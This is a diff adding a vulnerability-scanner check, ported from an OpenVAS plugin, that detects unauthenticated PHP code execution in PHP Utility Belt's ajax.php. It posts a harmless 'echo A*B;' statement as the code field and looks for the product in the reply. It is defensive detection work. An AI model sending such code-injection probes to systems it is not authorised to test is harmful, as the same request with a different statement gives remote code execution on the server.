@@ -1,0 +1,80 @@
+# PHP Utility Belt — ajax.php evaluates PHP code posted by an unauthenticated client
+#
+# PHP Utility Belt is a developer toolbox whose ajax.php runs the PHP code of the `code` form field (the "Run PHP"
+# tool) without any authentication, so anyone who reaches the page executes code on the web server.
+#
+# Detection (QoD 97, benign proof): POST code=echo A*B; to ajax.php with A and B random four-digit numbers, under
+# the web root, /php-utility-belt and /phpub. The reply must be HTTP 200 and hold the product A*B; the request only
+# carries the multiplication, so an echoing or static server does not reproduce it. Nothing is written on the target
+# (the source check writes a phpinfo() file with fwrite(); this feed only prints a number).
+#
+# Source: Greenbone/OpenVAS NASL 2016/gb_php_utility_belt_mult_vuln.nasl (OID 1.3.6.1.4.1.25623.1.0.807614,
+# GPL-2.0-only). No CVE is assigned.
+uid: 2113edf1-0120-4f34-942f-c9ebd3b6ee23
+name: "PHP Utility Belt ajax.php remote PHP code execution"
+description: |
+  PHP Utility Belt's ajax.php script runs the PHP code sent in the code form field without authentication, so a
+  remote client executes code in the web server's context.
+
+  The test posts a PHP statement that prints the product of two random numbers to ajax.php (web root,
+  /php-utility-belt and /phpub) and reports the finding when the reply holds that product, which only appears when
+  the server evaluated the statement. Nothing is written to the target.
+cves: []
+severity: high
+category: rce
+confidence_base: 0.30
+tags: [php-utility-belt, php, rce, code-execution, unauthenticated, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Greenbone/OpenVAS NASL: 2016/gb_php_utility_belt_mult_vuln.nasl
+
+steps:
+  - id: build
+    action: script
+    store_as: p
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: "" + a, b: "" + b, prod: "" + (a * b) }
+
+  - id: init-hit
+    action: set_var
+    var_name: hit
+    var_value: false
+    loop:
+      var: dir
+      over: ["", "/php-utility-belt", "/phpub"]
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {status: 0, body: ""}
+
+  - id: exec
+    action: http_request
+    method: POST
+    path: "{{dir}}/ajax.php"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 8
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "code=echo+{{p.a}}*{{p.b}}%3B"
+    store_as: run
+
+  - id: report
+    action: match
+    source: run.body
+    pattern: "."
+    condition: "run.status == 200 && stridx(run.body, p.prod) >= 0 && stridx(run.body, p.a + \"*\" + p.b) < 0"
+    on_match:
+      finding:
+        title: "PHP Utility Belt ajax.php executes unauthenticated PHP code"
+        description: "ajax.php under '{{dir}}' on port {{port}} evaluated a PHP statement posted without authentication and printed the product of two random numbers, so remote PHP code execution is possible."
+        remediation: "Remove PHP Utility Belt from the server or restrict it to trusted users behind authentication; it is meant for local development only."
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "POST ajax.php (dir '{{dir}}') with code=echo {{p.a}}*{{p.b}}; returned {{p.prod}}"
+      stop: true
